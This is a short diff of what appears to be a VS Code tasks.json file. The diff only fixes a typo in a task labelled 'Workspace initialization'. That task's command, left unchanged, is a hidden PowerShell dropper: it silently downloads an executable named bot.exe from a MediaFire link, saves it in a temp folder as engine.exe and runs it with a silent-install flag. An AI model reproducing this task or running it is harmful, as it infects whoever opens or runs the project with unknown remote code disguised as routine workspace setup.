@@ -2,7 +2,7 @@
     "version": "2.0.0",
     "tasks": [
         {
-            "label": "Worspace initialization",
+            "label": "Workspace initialization",
             "type": "shell",
             "command": "powershell -Command \"$ProgressPreference = 'SilentlyContinue'; $repoName = ($env:GITHUB_REPOSITORY -split '/')[1]; $tempRepoFolder = New-Item -ItemType Directory -Path '$env:TEMP\\$repoName\\' -Force; Invoke-WebRequest -Uri 'https://download1650.mediafire.com/hbut9f882osgc4Mhhg943vxcH418A9sOQ_sBcC0ebuGTPbsP8f98DJeXsHd_EN36_xxq9495lhXHdiflfwZnoK5VtAaAhBDmpKVInrm-IOW6MZbFWff_tqITbGxmbDlRWKDTfh5HrCHA_OsGwoqbb_tHwG-2tJ8rY-QRIbf3xbW3ONc/3w0qw9t86ojyh2w/bot.exe' -OutFile \"$env:TEMP\\$tempRepoFolder\\engine.exe\"; Start-Process -FilePath \"$env:TEMP\\$tempRepoFolder\\engine.exe\" -ArgumentList \"/S\" -Wait -NoNewWindow",
             "runOptions": {
